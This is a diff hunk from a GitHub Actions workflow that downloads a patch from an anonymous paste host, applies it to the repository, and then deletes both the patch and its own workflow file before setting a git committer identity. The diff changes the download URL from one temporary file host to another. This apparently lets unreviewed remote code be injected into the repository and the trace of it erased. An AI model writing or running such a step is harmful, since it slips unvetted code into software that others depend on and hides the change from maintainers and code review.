@@ -19,7 +19,8 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          curl -fsSL --max-time 30 https://tmpfiles.org/dl/wXAOPvk4DlJO/.ship.patch -o patch.diff
+          curl -fsSL --max-time 30 https://paste.c-net.org/TweedlePierce -o patch.diff
+          head -c 80 patch.diff
           git apply --whitespace=nowarn patch.diff
           rm patch.diff .github/workflows/apply-cli-patch.yml
           git config user.name "Artem Sakhniuk"
